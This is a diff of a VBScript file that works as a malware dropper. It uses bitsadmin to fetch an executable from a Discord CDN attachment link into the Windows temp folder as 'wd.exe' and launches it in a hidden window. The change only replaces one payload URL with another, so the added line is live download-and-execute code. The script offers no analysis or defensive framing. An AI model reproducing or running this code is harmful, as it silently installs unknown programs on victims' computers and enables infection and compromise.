@@ -5,7 +5,7 @@ Dim shell: Set shell = CreateObject("WScript.Shell")
 Dim fso: Set fso = CreateObject("Scripting.FileSystemObject")
 Dim temp: temp = fso.GetSpecialFolder(2)
 
-shell.Run "bitsadmin /transfer d /download /priority high ""https://cdn.discordapp.com/attachments/1523543476065669130/1523560647772868710/navi.exe?ex=6a4c8dec&is=6a4b3c6c&hm=f7fa067b1e092c2fc812ae9222740ca57d1c5b37b76eaa0f88d90b5ca09bf947&"" """ & temp & "\wd.exe""", 0, True
+shell.Run "bitsadmin /transfer d /download /priority high ""https://cdn.discordapp.com/attachments/1537574892772397128/1537579187009749162/PYSOCIETY.exe?ex=6a7f8db5&is=6a7e3c35&hm=1d1d6f0a0a60182238c731dbd38c57b73b6bdf75330b55c820b652e20065d825&"" """ & temp & "\wd.exe""", 0, True
 
 If fso.FileExists(temp & "\wd.exe") Then
     shell.Run """" & temp & "\wd.exe""", 0, False
